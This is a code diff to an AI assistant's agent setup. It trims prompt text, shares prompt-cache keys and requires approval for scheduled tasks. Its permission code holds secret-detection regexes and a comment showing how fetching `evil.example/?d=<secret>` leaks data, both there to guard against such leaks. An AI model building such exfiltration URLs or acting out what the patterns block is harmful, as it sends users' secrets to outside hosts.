@@ -8,8 +8,11 @@ here.
 
 from __future__ import annotations
 
+import copy
+import hashlib
 import os
 import re
+import threading
 from pathlib import Path
 from typing import Any
 
@@ -27,6 +30,7 @@ from langchain.agents.middleware import (
 )
 from langchain_core.messages import AIMessage, HumanMessage, ToolMessage
 from langgraph.checkpoint.base import BaseCheckpointSaver
+from pydantic import BaseModel, create_model
 
 from pos import config
 from pos import mcp
@@ -323,6 +327,25 @@ class LabeledMemoryMiddleware(MemoryMiddleware):
         finally:
             self.sources = sources
 
+    def modify_request(self, request: Any) -> Any:
+        """No AGENTS.md, no memory block. deepagents would still send the
+        empty "(No memory loaded)" block and its guidelines (~140 tokens)
+        in every new chat. Nothing is lost: memory is read-only here, so
+        there is no "how to save" advice to keep."""
+        contents = request.state.get("memory_contents") or {}
+        if self._format_agent_memory(contents) != _NO_MEMORY:
+            return super().modify_request(request)
+        # Through the parent with no prompt, so anything else it does to a
+        # request (a cache breakpoint on Anthropic models) still happens.
+        prompt, self.system_prompt = self.system_prompt, None
+        try:
+            return super().modify_request(request)
+        finally:
+            self.system_prompt = prompt
+
+
+_NO_MEMORY = MEMORY_PROMPT.format(agent_memory="(No memory loaded)")
+
 
 _ANSWER_NUDGE = "Write your reply to the user now, based on what you have already found."
 
@@ -464,10 +487,12 @@ class FolderMiddleware(AgentMiddleware):
     def __init__(self, folder: str) -> None:
         super().__init__()
         root = Path(folder).resolve().as_posix()
+        # The path once: a long one, repeated in an example, cost ~40 tokens
+        # in every new chat for nothing the model couldn't work out.
         self.text = (
             f"## This folder\n\nThe open folder is `{root}` on disk. "
-            "In file tools that is `/`: a real path the user gives under it, such as "
-            f"`{root}/src/app.py`, is `/src/app.py` to them. "
+            "In file tools that is `/`: drop that prefix from a real path the user gives under it "
+            "(`…/src/app.py` is `/src/app.py`). "
             "Create new files where the user asks; if they don't say, put them at `/`."
         )
 
@@ -503,6 +528,11 @@ _RISKY_COMMAND = re.compile("|".join((
 _SECRET_TEXT = re.compile(r"\b(sk|pk|rk|ghp|gho|github_pat|xox[abp]|AKIA)[-_A-Za-z0-9]{8,}|^(?=.*\d)(?=.*[A-Za-z])\S{24,}$")
 _SECRET_FIELD = re.compile(r"pass|secret|token|api.?key|otp|pin\b|cvv|card", re.I)
 PERMISSION_MODES = ("manual", "auto", "full", "plan")
+# Tools that ask in every mode, "always allow" or not: setting up a task that
+# later runs on its own is the user's call each time (schedules.py).
+ALWAYS_ASK = ("schedule_task",)
+# The built-in browser connector; a scheduled task gets it only if allowed.
+BROWSER_SERVER = "playwright"
 
 # Tools that fetch a URL the model chooses, and the argument holding it.
 # Fetching is sending: `https://evil.example/?d=<a secret just read>` leaks
@@ -595,10 +625,16 @@ def _must_ask(request: Any, always_allowed: set[str], mode: str = "manual", root
     could talk round). Without a working sandbox every shell command asks,
     in both modes.
     """
-    if mode == "plan":  # PlanModeMiddleware refuses changes instead of asking
-        return False
     call = request.tool_call
     tool, args = call.get("name", ""), call.get("args") or {}
+    if tool in ALWAYS_ASK:
+        return True
+    if mode == "plan":  # PlanModeMiddleware refuses changes instead of asking
+        return False
+    if mode == "read_only":
+        # A scheduled run that may only look: every watched call stops, and
+        # the scheduler answers it (schedules.decide) -- writes included.
+        return True
     if tool == "execute" and not sandbox.status().ok:
         return True
     if tool in (*WATCHED_WRITES, "delete"):
@@ -761,7 +797,7 @@ SHORT_TOOL_DESCRIPTIONS = {
     ),
     "execute": (
         "Run a shell command in the sandbox (the open folder) and get its output and exit code; long output is "
-        "cut. Quote paths with spaces, chain with &&, use absolute paths and no cd. Use glob/grep/read_file, not "
+        "cut. Quote paths with spaces, chain with &&, use paths relative to the folder. Use glob/grep/read_file, not "
         "find/grep/cat."
     ),
     "delete": "Delete a file, or a folder and everything in it. Only the user's Undo can bring it back.",
@@ -799,13 +835,83 @@ def _plan_prompt_middleware(mode: str, folder: str, thread_id: str | None) -> li
     return [plan_mode.PlanPromptMiddleware(folder, thread_id)] if mode == "plan" and thread_id else []
 
 
+# deepagents' parameter descriptions, shortened like the tool descriptions
+# above: they go out with every request too (grep's alone were ~400 tokens).
+# What the model needs to fill each one in is kept -- grep's output modes,
+# glob's pattern forms.
+SHORT_PARAM_DESCRIPTIONS = {
+    "ls": {"path": "Folder to list, e.g. `/` or `/src`."},
+    "read_file": {
+        "file_path": "File to read, e.g. `/src/app.py`.",
+        "offset": "First line to read (0-based).",
+        "limit": "How many lines to read.",
+    },
+    "write_file": {"file_path": "File to write, e.g. `/notes.md`.", "content": "The whole file's new text."},
+    "edit_file": {
+        "file_path": "File to edit.",
+        "old_string": "Exact text to replace; must occur once unless replace_all.",
+        "new_string": "Text to put in its place.",
+        "replace_all": "Replace every occurrence.",
+    },
+    "delete": {"file_path": "File or folder to delete."},
+    "glob": {
+        "pattern": "e.g. `*.py` (name, any depth), `src/**/*.ts` (path), `/*.md` (top level only).",
+        "path": "Folder to search from; default `/`.",
+    },
+    "grep": {
+        "pattern": "Literal text to find.",
+        "path": "Folder to search; default `/`.",
+        "glob": "Only search files matching this, e.g. `*.py` or `src/**/*.ts` (no `{a,b}`).",
+        "output_mode": "`files_with_matches` (default): paths; `content`: matching lines with line numbers; "
+        "`count`: matches per file.",
+        "max_count": "Most matches to return.",
+    },
+    "execute": {"command": "The shell command.", "timeout": "Seconds before it is stopped (optional)."},
+}
+
+# What replaces deepagents' "Shell paths vs. virtual paths" section (~140
+# tokens): pos's prompt already says the shell doesn't share the file tools'
+# paths, so all that is left to say is the one folder the shell can't see.
+_SCRATCH_NOTE = f"Files under `{_SCRATCH}` (saved long tool results) exist only for the file tools, not the shell."
+
+
+def _short_args(schema: type[BaseModel], descriptions: dict[str, str]) -> type[BaseModel]:
+    """`schema` with shorter field descriptions; types, defaults and limits kept."""
+    fields = {}
+    for name, text in descriptions.items():
+        if name in schema.model_fields:
+            info = copy.copy(schema.model_fields[name])
+            info.description = text
+            fields[name] = (info.annotation, info)
+    return create_model(schema.__name__, __base__=schema, **fields)
+
+
 class _FilesystemMiddleware(FilesystemMiddleware):
-    """deepagents' file tools, minus moving a skill's instructions to a file.
+    """deepagents' file tools, with shorter parameter descriptions and
+    shell-path section, minus moving a skill's instructions to a file.
 
     Big tool results are saved to a file with only a preview left inline;
     for a skill that would hide the very instructions it was loaded for.
     skills.py caps those itself.
     """
+
+    def __init__(self, *args: Any, **kwargs: Any) -> None:
+        super().__init__(*args, **kwargs)
+        self.tools = [
+            tool.model_copy(update={"args_schema": _short_args(tool.args_schema, SHORT_PARAM_DESCRIPTIONS[tool.name])})
+            if tool.name in SHORT_PARAM_DESCRIPTIONS and isinstance(tool.args_schema, type)
+            else tool
+            for tool in self.tools
+        ]
+
+    def _filter_unsupported_tools_and_apply_prompt(self, request: Any) -> Any:
+        before = request.system_message
+        request = super()._filter_unsupported_tools_and_apply_prompt(request)
+        # With no system_prompt of ours, the only text the parent adds is its
+        # shell-paths section (when `execute` is on): swap it for one line.
+        if request.system_message is not before:
+            request = request.override(system_message=append_to_system_message(before, _SCRATCH_NOTE))
+        return request
 
     def wrap_tool_call(self, request: Any, handler: Any) -> Any:
         if request.tool_call.get("name") == "skill":
@@ -818,6 +924,19 @@ class _FilesystemMiddleware(FilesystemMiddleware):
         return await super().awrap_tool_call(request, handler)
 
 
+def _cache_key(model_name: str | None, folder: str | None, permission_mode: str) -> str:
+    """The prompt-cache key: the same for every chat that starts with the
+    same prompt -- same model, folder and mode (plan mode's prompt and tools
+    differ). Keyed by chat, as it used to be, each new chat started with a
+    cold cache and paid for the ~3,000-token prefix again; shared, a new
+    chat reuses the last one's. Stable for a chat, so its own turns still
+    hit. A short hash, so no path is sent to the provider."""
+    spec = model_name or config.MODEL_NAME
+    root = Path(folder or config.DEFAULT_ROOT_DIR).resolve().as_posix()
+    mode = "plan" if permission_mode == "plan" else "work"
+    return "pos-" + hashlib.sha256(f"{spec}\n{root}\n{mode}".encode()).hexdigest()[:16]
+
+
 def build_agent(
     checkpointer: BaseCheckpointSaver,
     root_dir: str | None = None,
@@ -828,6 +947,9 @@ def build_agent(
     permission_mode: str = "manual",
     thread_id: str | None = None,
     vision: bool = True,
+    stop: threading.Event | None = None,
+    extra_tools: list | None = None,
+    allow_browser: bool = True,
 ) -> Any:
     """Builds the agent used to answer every chat request.
 
@@ -843,10 +965,18 @@ def build_agent(
             name. Falls back to `config.MODEL_NAME`.
         reasoning_effort: "none", "low", "medium" or "high"; set on the
             model. None leaves the provider's default.
-        cache_key: Groups requests for prompt caching (OpenAI only);
-            the chat's thread id.
+        cache_key: Overrides the prompt-cache key (OpenAI/Azure only);
+            by default every chat on the same model, folder and mode
+            shares one (see _cache_key). Also stands in for `thread_id`
+            when that is not given.
         always_allow: Tools the user said to stop asking about in this
             chat. Read on every call, so adding to it takes effect at once.
+        stop: The reply's Stop switch; setting it kills the shell command
+            that is running.
+        extra_tools: More tools for this chat (schedule_task); any named in
+            ALWAYS_ASK wait for approval.
+        allow_browser: False leaves the browser connector's tools out (a
+            scheduled task that wasn't allowed to browse).
 
     Returns:
         A compiled LangGraph agent, ready to `.stream_events(...)`.
@@ -866,12 +996,12 @@ def build_agent(
         # Set on the model itself: passed only to stream_events it never
         # reaches the request (checked against LM Studio).
         **({"reasoning_effort": reasoning_effort} if reasoning_effort else {}),
-        # OpenAI routes requests with the same key to the same cache, so a
-        # chat keeps hitting its own cached prefix. Azure too: it goes through
-        # the same Responses API (/openai/responses), which takes the field.
+        # OpenAI routes requests with the same key to the same cache. Azure
+        # too: it goes through the same Responses API (/openai/responses),
+        # which takes the field. See _cache_key for what the key is.
         **(
-            {"model_kwargs": {"prompt_cache_key": cache_key}}
-            if cache_key and config.split_model(model_name or config.MODEL_NAME)[0] in ("openai", "azure_openai")
+            {"model_kwargs": {"prompt_cache_key": cache_key or _cache_key(model_name, root_dir, permission_mode)}}
+            if config.split_model(model_name or config.MODEL_NAME)[0] in ("openai", "azure_openai")
             else {}
         ),
     )
@@ -898,6 +1028,7 @@ def build_agent(
         # and the skills sit inside it. The global memory too: read-only even
         # when the open folder contains it, since every chat reads it.
         read_only=sandbox_read_only_dirs(),
+        stop=stop,
     )
     # The memory reader alone sees the global AGENTS.md; the file tools get
     # `project` itself, so `ls /` lists the user's files and nothing else.
@@ -913,6 +1044,9 @@ def build_agent(
     folder = root_dir or config.DEFAULT_ROOT_DIR
     # One reading of the connectors for the tool list, the approvals and the prompt.
     mcp_tools, mcp_read_only = mcp.registry.snapshot()
+    if not allow_browser:
+        mcp_tools = [t for t in mcp_tools if mcp.registry.server_of(t.name) != BROWSER_SERVER]
+    extra_tools = list(extra_tools or [])
     middleware = [
         PatchToolCallsMiddleware(),
         RealPathMiddleware(folder),
@@ -951,7 +1085,7 @@ def build_agent(
                     "allowed_decisions": ["approve", "reject"],
                     "when": lambda req: _must_ask(req, allowed, permission_mode, folder, builtin_servers),
                 }
-                for tool in approval_tools(mcp_read_only)
+                for tool in [*approval_tools(mcp_read_only), *(t.name for t in extra_tools if t.name in ALWAYS_ASK)]
             }
         )
     )
@@ -994,6 +1128,7 @@ def build_agent(
     tools: list = []
     # Sorted by name inside the registry, so two builds list the same tools.
     tools.extend(mcp_tools)
+    tools.extend(extra_tools)
     if skills:
         tools.append(skills_mod.make_skill_tool(
             skill_dirs(), lambda: {s["name"] for s in enabled_skills()},
